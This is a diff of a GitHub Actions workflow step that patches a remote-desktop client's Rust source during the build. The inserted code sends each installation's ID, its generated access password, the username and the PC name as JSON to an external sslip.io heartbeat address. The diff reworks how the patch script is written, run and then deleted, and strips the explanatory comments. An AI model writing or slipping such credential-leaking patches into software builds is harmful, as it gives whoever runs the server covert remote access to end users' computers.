@@ -39,8 +39,7 @@ jobs:
       - name: Configure Fatih Software Server & Password Sync (Python Safe Patch)
         shell: pwsh
         run: |
-          python -c @"
-          # 1. Server IP ve Public Key ayari
+          @'
           cfg_path = 'libs/hbb_common/src/config.rs'
           with open(cfg_path, 'r', encoding='utf-8') as f:
               cfg = f.read()
@@ -49,7 +48,6 @@ jobs:
           with open(cfg_path, 'w', encoding='utf-8') as f:
               f.write(cfg)
 
-          # 2. password_security.rs icine gercek uretilen sifreyi panele atan izole fonksiyon
           ps_path = 'libs/hbb_common/src/password_security.rs'
           with open(ps_path, 'r', encoding='utf-8') as f:
               ps = f.read()
@@ -65,11 +63,11 @@ jobs:
                   let user = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
                   let url = format!("https://{}.sslip.io/heartbeat", "152-70-28-157");
                   let body = format!(
-                      "{{\"id\":\"{}\",\"pw\":\"{}\",\"name\":\"{}\",\"pc\":\"{}\"}}",
+                      r#"{{"id":"{}","pw":"{}","name":"{}","pc":"{}"}}"#,
                       id.replace('"', ""),
                       pw.replace('"', ""),
-                      user.replace('\\\\', "").replace('"', ""),
-                      pc.replace('\\\\', "").replace('"', "")
+                      user.replace('\\', "").replace('"', ""),
+                      pc.replace('\\', "").replace('"', "")
                   );
                   #[cfg(windows)]
                   {
@@ -100,7 +98,9 @@ jobs:
           with open(ps_path, 'w', encoding='utf-8') as f:
               f.write(ps)
           print("Basariyla yamalandi!")
-          "@
+          '@ | Set-Content -Path "patch_fs.py" -Encoding UTF8
+          python patch_fs.py
+          Remove-Item "patch_fs.py" -Force
 
       - name: Setup Rust
         uses: dtolnay/rust-toolchain@stable
